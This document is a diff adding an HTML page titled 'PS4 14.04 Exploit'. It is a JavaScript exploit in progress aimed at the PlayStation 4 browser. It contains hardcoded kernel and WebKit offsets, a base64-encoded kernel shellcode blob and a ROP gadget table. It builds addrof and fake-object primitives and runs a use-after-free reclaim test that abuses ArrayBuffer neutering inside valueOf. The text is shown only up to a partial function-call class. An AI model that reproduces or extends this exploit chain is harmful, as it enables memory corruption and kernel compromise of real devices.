@@ -1,0 +1,1671 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>PS4 14.04 Exploit</title></head>
+<body style="background:#000;color:#0f0;font:12px monospace;margin:0;padding:8px">
+<pre id="console"></pre>
+<script>
+'use strict';
+
+// ============================================================
+// LOGGER
+// ============================================================
+var logger = {
+  verbose: true,
+  init: function() { this.con = document.getElementById('console'); },
+  info: function(m) { this._log('[+]', m); },
+  error: function(m) { this._log('[-]', m); },
+  debug: function(m) { if (this.verbose) this._log('[*]', m); },
+  _log: function(p, m) {
+    if (!this.con) return;
+    this.con.append(p + ' ' + String(m).replace(/\n/g, '\n' + p + ' ') + '\n');
+    this.con.scrollTop = this.con.scrollHeight;
+  }
+};
+
+window.onerror = function(message, source, line, column, error) {
+  var msg = message;
+  if (error && error.stack) msg += '\n' + error.stack;
+  else msg += '\n@' + source + ':' + line + ':' + column;
+  logger.error(msg);
+  return true;
+};
+window.onunhandledrejection = function(event) {
+  var err = event.reason;
+  var msg = err && err.message ? err.message : String(err);
+  if (err && err.stack) msg += '\n' + err.stack;
+  logger.error(msg);
+};
+
+// ============================================================
+// BINT CLASS — 64-bit integer arithmetic
+// ============================================================
+class BInt {
+  constructor() {
+    var lo = 0, hi = 0;
+    var args = arguments;
+    switch (args.length) {
+      case 0: break;
+      case 1:
+        var value = args[0];
+        switch (typeof value) {
+          case 'boolean': lo = value ? 1 : 0; break;
+          case 'number':
+            if (Number.isNaN(value)) throw new TypeError('NaN');
+            if (Number.isInteger(value)) {
+              if (!Number.isSafeInteger(value)) throw new RangeError('unsafe int ' + value);
+              lo = value >>> 0;
+              hi = Math.floor(value / 0x100000000) >>> 0;
+            } else {
+              BInt.View.setFloat64(0, value, true);
+              lo = BInt.View.getUint32(0, true);
+              hi = BInt.View.getUint32(4, true);
+            }
+            break;
+          case 'string':
+            if (value.charCodeAt(0) === 0x30 && value.charCodeAt(1) === 0x78) value = value.slice(2);
+            if (value.length > 16) throw new RangeError('hex too long');
+            if (!BInt.Hex.test(value)) throw new RangeError('bad hex');
+            value = value.padStart(16, '0');
+            hi = parseInt(value.slice(0, 8), 16);
+            lo = parseInt(value.slice(8), 16);
+            break;
+          case 'object':
+            if (value !== null) {
+              if (Number.isInteger(value.lo) && Number.isInteger(value.hi)) {
+                lo = value.lo >>> 0; hi = value.hi >>> 0; break;
+              } else if (ArrayBuffer.isView(value) && value.byteLength === 8) {
+                new Uint8Array(BInt.View.buffer).set(new Uint8Array(value.buffer, value.byteOffset, value.byteLength));
+                lo = BInt.View.getUint32(0, true); hi = BInt.View.getUint32(4, true); break;
+              }
+            }
+          default: throw new TypeError('unsupported BInt input');
+        }
+        break;
+      case 2:
+        hi = args[0]; lo = args[1];
+        if (!Number.isInteger(hi) || !Number.isInteger(lo)) throw new RangeError('not int');
+        hi >>>= 0; lo >>>= 0;
+        break;
+      default: throw new TypeError('too many args');
+    }
+    this.lo = lo; this.hi = hi;
+  }
+  get i() {
+    var h = this.hi | 0;
+    if (h < -0x200000 || h > 0x1fffff) throw new RangeError(this.toString() + ' outside safe range');
+    return h * 0x100000000 + this.lo;
+  }
+  get u() {
+    if (this.hi > 0x1fffff) throw new RangeError(this.toString() + ' outside safe range');
+    return this.hi * 0x100000000 + this.lo;
+  }
+  get d() {
+    var hw = this.hi >>> 16;
+    if (hw === 0xffff || hw === 0xfffe) throw new RangeError(this.toString() + ' bad double');
+    BInt.View.setUint32(0, this.lo, true);
+    BInt.View.setUint32(4, this.hi, true);
+    return BInt.View.getFloat64(0, true);
+  }
+  toString() { return '0x' + this.hi.toString(16).padStart(8, '0') + this.lo.toString(16).padStart(8, '0'); }
+  [Symbol.toPrimitive](hint) { return hint === 'number' ? this.i : this.toString(); }
+  cmp(v) { v = v instanceof BInt ? v : new BInt(v); if (this.hi !== v.hi) return this.hi > v.hi ? 1 : -1; if (this.lo !== v.lo) return this.lo > v.lo ? 1 : -1; return 0; }
+  gt(v) { return this.cmp(v) > 0; }
+  gte(v) { return this.cmp(v) >= 0; }
+  lt(v) { return this.cmp(v) < 0; }
+  lte(v) { return this.cmp(v) <= 0; }
+  eq(v) { v = v instanceof BInt ? v : new BInt(v); return this.hi === v.hi && this.lo === v.lo; }
+  neq(v) { v = v instanceof BInt ? v : new BInt(v); return this.hi !== v.hi || this.lo !== v.lo; }
+  add(v) {
+    v = v instanceof BInt ? v : new BInt(v);
+    var lo = this.lo + v.lo, c = lo > 0xffffffff ? 1 : 0, hi = this.hi + v.hi + c;
+    if (hi > 0xffffffff) throw new RangeError('add overflow');
+    return BInt.New(hi, lo);
+  }
+  sub(v) {
+    v = v instanceof BInt ? v : new BInt(v);
+    if (this.hi < v.hi || (this.hi === v.hi && this.lo < v.lo)) throw new RangeError('sub underflow');
+    var b = this.lo < v.lo ? 1 : 0;
+    return BInt.New(this.hi - v.hi - b, this.lo - v.lo);
+  }
+  mul(v) {
+    v = v instanceof BInt ? v : new BInt(v);
+    var a0 = this.lo & 0xffff, a1 = this.lo >>> 16, a2 = this.hi & 0xffff, a3 = this.hi >>> 16;
+    var b0 = v.lo & 0xffff, b1 = v.lo >>> 16, b2 = v.hi & 0xffff, b3 = v.hi >>> 16;
+    if ((a3 && (b1|b2|b3)) || (b3 && (a1|a2)) || (a2 && b2)) throw new RangeError('mul overflow');
+    var c0 = a0*b0, c1 = (c0>>>16) + a1*b0, c2 = Math.floor(c1/0x10000);
+    c1 = (c1 & 0xffff) + a0*b1; c2 += Math.floor(c1/0x10000); c0 &= 0xffff; c1 &= 0xffff;
+    c2 += a2*b0 + a1*b1 + a0*b2; var c3 = Math.floor(c2/0x10000); c2 &= 0xffff;
+    c3 += a3*b0 + a2*b1 + a1*b2 + a0*b3;
+    if (c3 > 0xffff) throw new RangeError('mul overflow');
+    return BInt.New(((c3<<16)|c2)>>>0, ((c1<<16)|c0)>>>0);
+  }
+  divmod(v) {
+    v = v instanceof BInt ? v : new BInt(v);
+    if (v.hi === 0 && v.lo === 0) throw new Error('div by zero');
+    if (this.hi === 0 && v.hi === 0) { var q = Math.floor(this.lo/v.lo); return { q: BInt.New(0, q>>>0), r: BInt.New(0, (this.lo - q*v.lo)>>>0) }; }
+    if (this.hi < v.hi || (this.hi === v.hi && this.lo < v.lo)) return { q: BInt.New(0,0), r: BInt.New(this.hi,this.lo) };
+    var rh=0,rl=0,qh=0,ql=0;
+    for (var i=63;i>=0;i--) { var top=rh>>>31; rh=((rh<<1)|(rl>>>31))>>>0; rl=((rl<<1)|((i<32?this.lo>>>i:this.hi>>>(i-32))&1))>>>0; if(top||rh>v.hi||(rh===v.hi&&rl>=v.lo)){var bw=rl<v.lo?1:0;rh=(rh-v.hi-bw)>>>0;rl=(rl-v.lo)>>>0;if(i<32)ql=(ql|(1<<i))>>>0;else qh=(qh|(1<<(i-32)))>>>0;} }
+    return { q: BInt.New(qh, ql), r: BInt.New(rh, rl) };
+  }
+  div(v) { return this.divmod(v).q; }
+  mod(v) { return this.divmod(v).r; }
+  xor(v) { v = v instanceof BInt ? v : new BInt(v); return BInt.New((this.hi^v.hi)>>>0, (this.lo^v.lo)>>>0); }
+  and(v) { v = v instanceof BInt ? v : new BInt(v); return BInt.New((this.hi&v.hi)>>>0, (this.lo&v.lo)>>>0); }
+  or(v) { v = v instanceof BInt ? v : new BInt(v); return BInt.New((this.hi|v.hi)>>>0, (this.lo|v.lo)>>>0); }
+  not() { return BInt.New(~this.hi>>>0, ~this.lo>>>0); }
+  shl(c) { if(c<0||c>63)throw new RangeError('shl');if(c===0)return BInt.New(this.hi,this.lo);var lo=c<32?(this.lo<<c)>>>0:0;var hi=c<32?((this.hi<<c)|(this.lo>>>(32-c)))>>>0:(this.lo<<(c-32))>>>0;return BInt.New(hi,lo); }
+  shr(c) { if(c<0||c>63)throw new RangeError('shr');if(c===0)return BInt.New(this.hi,this.lo);var lo=c<32?((this.lo>>>c)|(this.hi<<(32-c)))>>>0:this.hi>>>(c-32);var hi=c<32?this.hi>>>c:0;return BInt.New(hi,lo); }
+  alignUp(a) { if(a<=0||((a&(a-1))!==0))throw new RangeError('align');var m=a-1;var lo=this.lo+m;var c=lo>0xffffffff?1:0;var hi=this.hi+c;if(hi>0xffffffff)throw new RangeError('alignUp overflow');lo&=~m;return BInt.New(hi,lo); }
+  alignDown(a) { if(a<=0||((a&(a-1))!==0))throw new RangeError('align');return BInt.New(this.hi,this.lo&~(a-1)); }
+  getBit(i) { if(i<0||i>63)throw new RangeError('bit');return(i<32?this.lo>>>i:this.hi>>>(i-32))&1; }
+  setBit(i,v) { if(i<0||i>63)throw new RangeError('bit');if(i<32){this.lo=(v?this.lo|(1<<i):this.lo&~(1<<i))>>>0;}else{i-=32;this.hi=(v?this.hi|(1<<i):this.hi&~(1<<i))>>>0;} }
+}
+BInt.View = new DataView(new ArrayBuffer(8));
+BInt.Hex = /^[0-9a-fA-F]*$/;
+BInt.New = function(hi, lo) { var v = new BInt(); v.hi = hi; v.lo = lo; return v; };
+
+// ============================================================
+// EXTENSIONS — Number, DataView
+// ============================================================
+Number.prototype.alignUp = function(a) { var m = a-1; return (this+m) & ~m; };
+Number.prototype.alignDown = function(a) { return this & ~(a-1); };
+Number.prototype.hex = function(padded, maxLength) { var s = this.toString(16); if(padded) s = s.padStart(maxLength||16,'0'); return '0x'+s; };
+Object.getPrototypeOf(Uint8Array.prototype).hex = function() { return Array.from(this, function(x){return x.hex();}).join(','); };
+
+DataView.prototype.getBInt = function(byteOffset, littleEndian) {
+  var lo = DataView.prototype.getUint32.call(this, byteOffset, littleEndian);
+  var hi = DataView.prototype.getUint32.call(this, byteOffset + 4, littleEndian);
+  return littleEndian ? BInt.New(hi, lo) : BInt.New(lo, hi);
+};
+DataView.prototype.setBInt = function(byteOffset, value, littleEndian) {
+  value = value instanceof BInt ? value : new BInt(value);
+  if (littleEndian) { DataView.prototype.setUint32.call(this, byteOffset, value.lo, true); DataView.prototype.setUint32.call(this, byteOffset+4, value.hi, true); }
+  else { DataView.prototype.setUint32.call(this, byteOffset, value.hi, false); DataView.prototype.setUint32.call(this, byteOffset+4, value.lo, false); }
+};
+
+// ============================================================
+// VERSION
+// ============================================================
+var version = {
+  console: undefined, major: undefined, minor: undefined,
+  init: function() {
+    var ua = navigator.userAgent;
+    logger.info('Agent: ' + ua);
+    var match = /PlayStation\s+(\d+)[/ ](\d+)\.(\d+)/.exec(ua);
+    if (!match) throw new Error('Unsupported user agent: ' + ua);
+    this.console = parseInt(match[1], 10);
+    this.major = parseInt(match[2], 10);
+    this.minor = parseInt(match[3], 16);
+  },
+  toString: function() { return this.major + '.' + this.minor.toString(16).padStart(2,'0'); }
+};
+
+// ============================================================
+// GLOBAL STATE
+// ============================================================
+var webkit_base, libc_base, libkernel_base, kernel_base;
+var fn = {};
+var structs = new Map();
+var syscalls = new Map();
+
+// ============================================================
+// IMPL — Hardcoded offsets for PS4 14.04
+// Resolved from wobkot impl_map proxy chain:
+//   14[4] → kernel offsets
+//   14[0] → lk__error
+//   13[0] → WebKit gadgets + import table offsets
+//   11[0x50] → WebKit structure offsets, libc strerror, pthread
+//   10[0x50] → lc_getcontext
+//   9[0] → base structure offsets, wk_RET, wk_POP_RBP_RET
+// ============================================================
+var impl = {
+  // kernel offsets (14[4])
+  k_kl_lock: 0xe6c30,
+  k_sysent_661: 0x190a760,
+  k_jmp_qword_ptr_rsi: 0xcf3f2c,
+  k_shellcode: 'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYFjfBsAuOsEAABBuesAAABBuusAAABmiYG8zi8AQbvrAAAAuJDp//9IgcIboXwAZomxc3wbAGaJuZN8GwBmRImBBItiAMaBzQoAAOvGgZ3aKwDrxoHh2isA68aBXdsrAOvGgaHbKwDrxoFN3SsA68aB/eErAOvGgc3iKwDrZkSJie+TYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgTYjOQDrZomBJHcbAMeB2HwbAJDpPAHHgZDnOwBIMcDDxoHarh8AN8aB3a4fADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
+
+  // libkernel offset (14[0])
+  lk__error: 0x25e70,
+
+  // libc offset (11[0x50])
+  lc_strerror: 0x10d00,
+
+  // libc getter (10[0x50]) — resolved after libc_base known
+  get lc_getcontext() { return libc_base.add(0xce544); },
+
+  // WebKit import table offsets (13[0])
+  wk_expm1_builtin: 0x2586880,
+  wk___imp___error: 0x3cb8cc8,
+  wk___imp_strerror: 0x3cb8cf0,
+
+  // WebKit structure offsets (11[0x50])
+  wk_TypedArray_m_mode: 0x28,
+  wk_TypedArray_m_byteOffset: 0x20,
+  wk_ArrayBuffer_m_contents_m_sizeInBytes: 0x30,
+  wk_ArrayBuffer_m_contents_m_maxByteLength: 0x38,
+  wk_JSGlobalObject_m_vm_topEntryFrame: 0x9cf0,
+
+  // WebKit structure offsets (9[0])
+  wk_JSFunction_m_function: 0x28,
+  wk_ArrayBuffer_m_contents_m_data: 0x10,
+
+  // WebKit function offsets (11[0x50])
+  wk_pthread_create: 0x2098,
+  wk_pthread_join: 0x20d8,
+
+  // WebKit gadgets (9[0]) — base gadgets
+  get wk_RET() { return webkit_base.add(0x32); },
+  get wk_POP_RBP_RET() { return webkit_base.add(0xb6); },
+
+  // WebKit gadgets (13[0])
+  get wk_LEAVE_RET() { return webkit_base.add(0x182f7); },
+  get wk_POP_R8_RET() { return webkit_base.add(0x9b311); },
+  get wk_POP_R9_RET() { return webkit_base.add(0x1dcfb1); },
+  get wk_POP_R11_RET() { return webkit_base.add(0xc01071); },
+  get wk_POP_R12_RET() { return webkit_base.add(0x200079); },
+  get wk_POP_R13_RET() { return webkit_base.add(0xc5c7a); },
+  get wk_POP_R14_RET() { return webkit_base.add(0xa5e91); },
+  get wk_POP_R15_RET() { return webkit_base.add(0x5c47f); },
+  get wk_POP_RAX_RET() { return webkit_base.add(0x10504); },
+  get wk_POP_RBX_RET() { return webkit_base.add(0x79e8); },
+  get wk_POP_RCX_RET() { return webkit_base.add(0x1bade); },
+  get wk_POP_RDX_RET() { return webkit_base.add(0x12c5ba); },
+  get wk_POP_RDI_RET() { return webkit_base.add(0x5c480); },
+  get wk_POP_RSI_RET() { return webkit_base.add(0x6e45e); },
+  get wk_POP_RSP_RET() { return webkit_base.add(0x6f017); },
+  get wk_ADD_RAX_RDI_RET() { return webkit_base.add(0x251db); },
+  get wk_MOV_RSP_RDI_RET() { return webkit_base.add(0x2aef7ae); },
+  get wk_MOV_QWORD_PTR_RDI_RAX_RET() { return webkit_base.add(0x548b); },
+  get wk_MOV_RAX_QWORD_PTR_RDI_RET() { return webkit_base.add(0xdeea0); },
+  get wk_MOV_QWORD_PTR_RDI_RSI_RET() { return webkit_base.add(0x26320); },
+  get wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX() { return webkit_base.add(0x2289e8e); },
+};
+
+// ============================================================
+// IMPL HELPER FUNCTIONS — make_fake_container, make_master, etc.
+// ============================================================
+
+// From 11[0x50] — includes byteOffset and mode fields
+impl.make_fake_container = function(jscell) {
+  var container = {
+    jscell: jscell,
+    butterfly: null,
+    vector: arw.victim,
+    length: true,
+    byteOffset: null,
+    mode: null,
+  };
+  delete container.butterfly;
+  delete container.byteOffset;
+  delete container.mode;
+  return container;
+};
+
+// From 11[0x50]
+impl.make_master = function(victim_addr) {
+  arw.victim.setBInt(0x10, victim_addr, true);
+  arw.victim.setBInt(impl.wk_TypedArray_m_byteOffset, 0, true);
+  arw.victim.setBInt(impl.wk_TypedArray_m_mode, 0x30, true);
+};
+
+// From 10[0]
+impl.fix_victim = function() {
+  var victim_addr = arw.addrof(arw.victim);
+  logger.debug('victim_addr: ' + victim_addr);
+  arw.view(victim_addr).setBInt(0x18, -1, true);
+};
+
+// From 11[0x50] — sets m_maxByteLength
+impl.ab_fake = function(ab, addr, len) {
+  var ab_addr = arw.addrof(ab);
+  var m_impl = arw.view(ab_addr).getBInt(0x10, true);
+  var m_data = arw.view(m_impl).getBInt(0x10, true);
+  ab.m_data = m_data;
+  arw.view(m_impl).setBInt(0, 2, true);
+  arw.view(m_impl).setBInt(impl.wk_ArrayBuffer_m_contents_m_data, addr, true);
+  arw.view(m_impl).setBInt(impl.wk_ArrayBuffer_m_contents_m_sizeInBytes, len, true);
+  arw.view(m_impl).setBInt(impl.wk_ArrayBuffer_m_contents_m_maxByteLength, len, true);
+};
+
+// From 11[0x50]
+impl.ab_free = function(ab) {
+  var ab_addr = arw.addrof(ab);
+  var m_impl = arw.view(ab_addr).getBInt(0x10, true);
+  arw.view(m_impl).setBInt(0, 0, true);
+  arw.view(m_impl).setBInt(impl.wk_ArrayBuffer_m_contents_m_data, ab.m_data, true);
+  arw.view(m_impl).setBInt(impl.wk_ArrayBuffer_m_contents_m_sizeInBytes, 0, true);
+  arw.view(m_impl).setBInt(impl.wk_ArrayBuffer_m_contents_m_maxByteLength, 0, true);
+};
+
+// From 9[0]
+impl.ab_data = function(ab) {
+  var ab_addr = arw.addrof(ab);
+  var m_impl = arw.view(ab_addr).getBInt(0x10, true);
+  return arw.view(m_impl).getBInt(impl.wk_ArrayBuffer_m_contents_m_data, true);
+};
+
+// ============================================================
+// MEMORY MANAGEMENT
+// ============================================================
+var mem = {
+  allocs: new Set(),
+  alloc: function(len, pair) {
+    var ab = new ArrayBuffer(len);
+    this.allocs.add(ab);
+    return pair ? [ab, ab.data()] : ab.data();
+  },
+  free: function(ab) { return this.allocs.delete(ab); },
+  free_all: function() { for (var ab of this.allocs) ab.free(); this.allocs.clear(); },
+  copy: function(dst, src, len) {
+    var su = new Uint8Array(ArrayBuffer.from(src, len));
+    var du = new Uint8Array(ArrayBuffer.from(dst, len));
+    du.set(su);
+  },
+  bset: function(addr, len, value) {
+    var u8 = new Uint8Array(ArrayBuffer.from(addr, len));
+    u8.fill(value || 0);
+  },
+  strlen: function(addr, max) {
+    max = max || 0x7fff;
+    var u8 = new Uint8Array(ArrayBuffer.from(addr, max));
+    var len = u8.indexOf(0);
+    if (len === -1) throw new Error('not null-terminated');
+    return len;
+  }
+};
+
+// ============================================================
+// ARW OBJECT — Arbitrary Read/Write via master/victim TypedArrays
+// ============================================================
+var arw = {
+  leak: { obj: 0 },
+  leak_addr: undefined,
+  master: new Uint32Array(8),
+  victim: new DataView(new ArrayBuffer(0x40)),
+  init: async function() {
+    logger.info('Initiate ARW...');
+
+    // === PROXY-BASED ADDROF (from wobkot userland.js) ===
+    function addrof() {
+      var objs = Array.prototype.slice.call(arguments);
+      class Leaker { leak() { return super.foo; } }
+      Leaker.prototype.__proto__ = new Proxy({}, {
+        get: function(target, propertyName, receiver) { return receiver; }
+      });
+      var leak = Leaker.prototype.leak;
+      var scope = (function() { return leak(); })();
+      var getter = function() {};
+      for (var i = 0; i < 0x10000; i++) getter[i] = i;
+      for (var i = 0; i < objs.length; i++) getter[i] = objs[i];
+      Object.defineProperty(scope, 'a', { get: getter, configurable: true });
+      var leak_symbol = Object(scope.a);
+      var leak_str = leak_symbol.toString().slice(7);
+      var addrs = new Array(objs.length);
+      var view = new DataView(new ArrayBuffer(8));
+      for (var i = 0; i < objs.length; i++) {
+        for (var j = 0; j < 4; j++) {
+          var c = leak_str.charCodeAt(i * 4 + j);
+          view.setUint8(j * 2, c & 0xff);
+          view.setUint8(j * 2 + 1, c >> 8);
+        }
+        addrs[i] = view.getBInt(0, true);
+      }
+      return addrs;
+    }
+
+    logger.info('addrof primitive ready, testing...');
+    var test_addrs = addrof(arw.leak);
+    logger.debug('test addrof result: ' + test_addrs[0]);
+    if (test_addrs[0].eq(0)) throw new Error('addrof returned null !!');
+    logger.info('addrof works !!');
+
+    // === BIGINT SSV FAKEOBJ (wobkot approach) ===
+    function _hexN(v) { return '0x' + v.toString(16); }
+
+    // Build the fake container for master/victim approach
+    var jscell_view = new DataView(new ArrayBuffer(8));
+    jscell_view.setInt32(0, 0x80, true);
+    jscell_view.setUint8(4, 0, true);
+    jscell_view.setUint8(5, 0x2c, true);
+    jscell_view.setUint8(6, 6, true);
+    jscell_view.setUint8(7, 1, true);
+    var container = impl.make_fake_container(jscell_view.getFloat64(0, true));
+
+    var leakAddrs = addrof(arw.leak, arw.master, arw.victim, container);
+    var leak_addr = leakAddrs[0], master_addr = leakAddrs[1];
+    var victim_addr = leakAddrs[2], container_addr = leakAddrs[3];
+    arw.leak_addr = leak_addr;
+    logger.debug('leak=' + leak_addr + ' master=' + master_addr);
+    logger.debug('victim=' + victim_addr + ' container=' + container_addr);
+
+    var fake_addr = container_addr.add(0x10);
+    logger.debug('fake_addr=' + fake_addr);
+
+    // --- UAF RECLAIM TEST (v47) ---
+    // v46 confirmed: postMessage transfer neuters AB, valueOf runs during TA set,
+    // writeOk=true after neutering. UAF WRITE IS CONFIRMED.
+    //
+    // Now test: can we RECLAIM the freed backing store with another AB?
+    // Inside valueOf: neuter AB1, allocate AB2(same size) -> might reclaim.
+    // After valueOf returns: JSC writes to freed memory -> modifies AB2's data.
+    // If AB2[0] = our written value -> CONFIRMED RECLAMATION!
+
+    logger.info('=== UAF RECLAIM TEST ===');
+
+    // Use Float64Array for 8-byte writes (full pointer width)
+    var AB_SIZE = 256;
+    var ab1 = new ArrayBuffer(AB_SIZE);
+    var ta1 = new Float64Array(ab1); // 32 elements (256/8)
+
+    // Fill ab1 with distinctive pattern
+    for (var i = 0; i < ta1.length; i++) ta1[i] = 1.1 + i;
+
+    // Marker value: a distinctive float64
+    var markerBuf = new ArrayBuffer(8);
+    var markerF64 = new Float64Array(markerBuf);
+    var markerU32 = new Uint32Array(markerBuf);
+    markerU32[0] = 0xDEAD1337;
+    markerU32[1] = 0xCAFEBABE;
+    var MARKER = markerF64[0];
+    logger.info('marker bits: 0x' + markerU32[1].toString(16) + markerU32[0].toString(16));
+
+    var reclaims = [];
+    var evil = {
+      valueOf: function() {
+        // Step 1: Neuter ab1 (free its 256-byte backing store)
+        window.postMessage(null, '*', [ab1]);
+
+        // Step 2: Reclaim with many same-size ABs
+        for (var ri = 0; ri < 200; ri++) {
+          var ab = new ArrayBuffer(AB_SIZE);
+          // Fill each with a unique pattern to identify which one got hit
+          var u32 = new Uint32Array(ab);
+          u32[0] = 0xCC000000 + ri; // Unique tag at offset 0
+          u32[1] = 0xCC000000 + ri;
+          reclaims.push(ab);
+        }
+
+        // Step 3: Return our marker value
+        // This will be written to offset 0 of the freed block (ta1[0])
+        return MARKER;
+      }
+    };
+
+    // Trigger the UAF: writes MARKER to freed block at offset 0
+    ta1[0] = evil;
+
+    // Check all reclaim ABs for the marker at offset 0-7
+    var hitIdx = -1;
+    for (var ci = 0; ci < reclaims.length; ci++) {
+      var dv = new DataView(reclaims[ci]);
+      var lo = dv.getUint32(0, true);
+      var hi = dv.getUint32(4, true);
+      if (lo === 0xDEAD1337 && hi === 0xCAFEBABE) {
+        hitIdx = ci;
+        logger.info('*** UAF HIT at reclaim[' + ci + ']! ***');
+        logger.info('  lo=0x' + lo.toString(16) + ' hi=0x' + hi.toString(16));
+        // Check the rest of this AB's data
+        var r8 = dv.getUint32(8, true);
+        var r12 = dv.getUint32(12, true);
+        logger.info('  [8]=0x' + r8.toString(16) + ' [12]=0x' + r12.toString(16));
+        break;
+      }
+    }
+
+    if (hitIdx === -1) {
+      // No hit in reclaims. Check if any has unexpected data at offset 0
+      logger.info('No exact marker hit. Checking for any corruption...');
+      var corrupted = 0;
+      for (var ci2 = 0; ci2 < reclaims.length; ci2++) {
+        var dv2 = new DataView(reclaims[ci2]);
+        var lo2 = dv2.getUint32(0, true);
+        var expected = 0xCC000000 + ci2;
+        if (lo2 !== expected) {
+          corrupted++;
+          if (corrupted <= 5) {
+            logger.info('  reclaim[' + ci2 + '] expected=0x' + expected.toString(16) + ' got=0x' + lo2.toString(16));
+          }
+        }
+      }
+      logger.info('Corrupted reclaim ABs: ' + corrupted + '/' + reclaims.length);
+    }
+
+    // Test B: Try different AB sizes (maybe size class is different)
+    if (hitIdx === -1) {
+      logger.info('=== Test B: Try size 128 ===');
+      var ab3 = new ArrayBuffer(128);
+      var ta3 = new Float64Array(ab3);
+      var reclaims3 = [];
+      var evil3 = {
+        valueOf: function() {
+          window.postMessage(null, '*', [ab3]);
+          for (var ri = 0; ri < 200; ri++) {
+            var ab = new ArrayBuffer(128);
+            var u32 = new Uint32Array(ab);
+            u32[0] = 0xDD000000 + ri;
+            u32[1] = 0xDD000000 + ri;
+            reclaims3.push(ab);
+          }
+          return MARKER;
+        }
+      };
+      ta3[0] = evil3;
+      var hit3 = -1;
+      for (var ci3 = 0; ci3 < reclaims3.length; ci3++) {
+        var dv3 = new DataView(reclaims3[ci3]);
+        if (dv3.getUint32(0, true) === 0xDEAD1337 && dv3.getUint32(4, true) === 0xCAFEBABE) {
+          hit3 = ci3;
+          logger.info('*** SIZE 128 HIT at reclaim[' + ci3 + ']! ***');
+          break;
+        }
+      }
+      if (hit3 === -1) {
+        // Check corruptions
+        var corr3 = 0;
+        for (var ci4 = 0; ci4 < reclaims3.length; ci4++) {
+          var dv4 = new DataView(reclaims3[ci4]);
+          if (dv4.getUint32(0, true) !== (0xDD000000 + ci4)) corr3++;
+        }
+        logger.info('Size 128 corrupted: ' + corr3 + '/' + reclaims3.length);
+      }
+    }
+
+    throw new Error('v47 UAF reclaim test complete');
+  },
+  view: function(addr) {
+    if (addr.eq(0)) throw new Error('Empty addr');
+    this.master[4] = addr.lo;
+    this.master[5] = addr.hi;
+    return this.victim;
+  },
+  addrof: function(obj) {
+    this.leak.obj = obj;
+    return this.view(this.leak_addr).getBInt(0x10, true);
+  },
+  fakeobj: function(addr) {
+    this.view(this.leak_addr).setBInt(0x10, addr, true);
+    return this.leak.obj;
+  }
+};
+
+// ============================================================
+// CLASSES — SyscallError, Stack, Frame, NativeFunction, Struct
+// ============================================================
+class SyscallError extends Error {
+  constructor(message) { super(message + '\n\terrno ' + errno() + ': ' + strerror()); this.name = 'SyscallError'; }
+}
+
+class Stack {
+  constructor(size) {
+    if (size % 8 !== 0) throw new Error('stack size not aligned');
+    if (size < 0x1000) throw new Error('stack too small');
+    this.view = new DataView(new ArrayBuffer(size));
+    this.reset();
+  }
+  reset() { new Uint8Array(this.view.buffer).fill(0); this.offset = this.view.byteLength; }
+  get sp() { return this.view.buffer.data().add(this.offset); }
+  prepare(insts, frame) {
+    this.reset();
+    for (var i = insts.length - 1; i >= 0; i--) {
+      if (this.offset < 8) throw new Error('Stack full');
+      var inst = insts[i];
+      switch (typeof inst) {
+        case 'boolean': case 'number': inst = new BInt(inst); break;
+        case 'string':
+          if (typeof frame === 'undefined') throw new Error('no frame');
+          inst = frame.instof(inst); break;
+        default:
+          if (!(inst instanceof BInt)) throw new Error('Invalid inst type ' + typeof inst);
+      }
+      this.offset -= 8;
+      this.view.setBInt(this.offset, inst, true);
+    }
+  }
+}
+
+class Frame {
+  constructor(list) {
+    if (!Array.isArray(list) || list.length === 0) throw new Error('bad frame list');
+    this.pop_view = new DataView(new ArrayBuffer(8));
+    this.view = new DataView(new ArrayBuffer(list.length * 8));
+    for (var i = 0; i < list.length; i++) {
+      var name = list[i];
+      if (typeof name !== 'string') throw new TypeError('not string');
+      if (name in this) throw new Error('duplicate: ' + name);
+      this[name] = i;
+    }
+  }
+  reset() { new Uint8Array(this.view.buffer).fill(0); }
+  instof(name) {
+    var as_value = false;
+    if (name.startsWith('[') && name.endsWith(']')) { name = name.slice(1, -1); as_value = true; }
+    if (name in this) return as_value ? this.get_value(name) : this.addrof(name);
+    throw new Error(name + ' not in frame');
+  }
+  addrof(name) { if (!(name in this)) throw new Error(name + ' not in frame'); return this.view.buffer.data().add(this[name] * 8); }
+  get_value(name) { if (!(name in this)) throw new Error(name + ' not in frame'); return this.view.getBInt(this[name] * 8, true); }
+  set_value(name, value) { if (!(name in this)) throw new Error(name + ' not in frame'); this.view.setBInt(this[name] * 8, value, true); }
+  valueof(insts, name) { insts.push('[' + name + ']'); }
+  store(insts, name) {
+    if (!(name in this)) throw new Error(name + ' not in frame');
+    insts.push(impl.wk_POP_RDI_RET); insts.push(name); insts.push(impl.wk_MOV_QWORD_PTR_RDI_RAX_RET);
+  }
+  load(insts, name) {
+    if (!(name in this)) throw new Error(name + ' not in frame');
+    insts.push(impl.wk_POP_RDI_RET); insts.push(name); insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+  }
+  pop(insts, gadget, name) {
+    if (!(name in this)) throw new Error(name + ' not in frame');
+    insts.push(impl.wk_POP_RAX_RET); insts.push(gadget);
+    insts.push(impl.wk_POP_RDI_RET); insts.push(this.pop_view.buffer.data()); insts.push(impl.wk_MOV_QWORD_PTR_RDI_RAX_RET);
+    insts.push(impl.wk_POP_RBX_RET); insts.push(name);
+    insts.push(impl.wk_POP_RAX_RET); insts.push(this.pop_view.buffer.data()); insts.push(impl.wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX);
+  }
+}
+
+class NativeFunction {
+  constructor(input, ret) {
+    this.ret = ret;
+    if (input instanceof BInt) { this.addr = input; }
+    else if (typeof input === 'number') { this.addr = get_syscall(input); this.id = input; }
+  }
+  invoke() {
+    var args = Array.prototype.slice.call(arguments);
+    if (args.length > 6) throw new Error('>6 args');
+    rop.reset();
+    rop.frame.set_value('rip', this.addr);
+    rop.frame.set_value('rax', this.id || 0);
+    var ctx = [];
+    var regs = ['rdi','rsi','rdx','rcx','r8','r9'];
+    for (var i = 0; i < regs.length; i++) {
+      var value = args[i] !== undefined ? args[i] : 0;
+      switch (typeof value) {
+        case 'boolean': case 'number': break;
